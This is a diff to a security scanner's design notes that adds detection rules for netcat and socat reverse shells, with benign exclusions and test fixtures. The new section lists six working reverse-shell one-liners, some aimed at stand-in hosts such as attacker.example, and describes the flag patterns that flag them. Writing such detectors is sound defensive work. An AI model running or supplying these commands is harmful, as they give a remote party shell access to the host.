@@ -205,6 +205,40 @@ Also not covered by these rules: a secret built into the request body by command
 
 None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures: `malicious-exfil-file-upload` (one line per new spelling), `benign-file-upload` (every false positive found in review, one per line).
 
+## Netcat and socat reverse shells
+
+The `/dev/tcp` rule above catches bash's own raw-socket reverse shell, but the two
+most common off-the-shelf reverse shells use a separate binary and passed on `main`:
+
+```
+nc -e /bin/sh 10.0.0.1 4444
+nc -c /bin/bash attacker.example 9001
+ncat --exec /bin/bash 10.0.0.1 4444
+nc.traditional -e /bin/sh 10.0.0.1 4444
+socat TCP:attacker.example:4444 EXEC:/bin/bash,pty,stderr
+socat OPENSSL:host:443 SYSTEM:/bin/sh
+```
+
+Two HIGH sink rules now catch them:
+
+- **netcat command execution.** `nc`, `ncat` or `netcat` (and the `nc.openbsd` /
+  `nc.traditional` alternates) with a `-e`/`-c`-style flag — matched
+  spelling-agnostically, so `-nve` and `-ne` count — or the `--exec` / `--sh-exec`
+  / `--lua-exec` long forms, whose value is a shell or interpreter (`/bin/sh`, a
+  bare `sh`/`bash`/`python`…). The flag needing a shell value is what separates it
+  from safe uses: a port check (`nc -vz host 443`, `nc -w 3 host 80`), a listener
+  (`nc -lvnp 4444`) and `ncat --ssl-cert cert.pem host 443` do not match, because
+  their flags carry a port, a timeout or a file, not a shell. The leading
+  non-word/non-dot guard stops a word ending in `nc` (`sync`, `func`) from tripping it.
+- **socat command execution.** A `socat` line with an `EXEC:` or `SYSTEM:` address
+  (either case) — the forms that run a program on the socket. A listener or tunnel
+  with no `EXEC`/`SYSTEM` (`socat TCP-LISTEN:8080,fork TCP:localhost:80`) and prose
+  about socat stay clean.
+
+None of Aeon's first-party skills use these forms, so no verdict changes. Fixtures:
+`malicious-nc-revshell` and `malicious-socat-revshell` (FAIL), `benign-nc-portcheck`
+(a port check and a plain tunnel, PASS).
+
 ## A note on query-string secrets
 
 A secret carried in a URL query string (`…?token=$GITHUB_TOKEN`) is a real
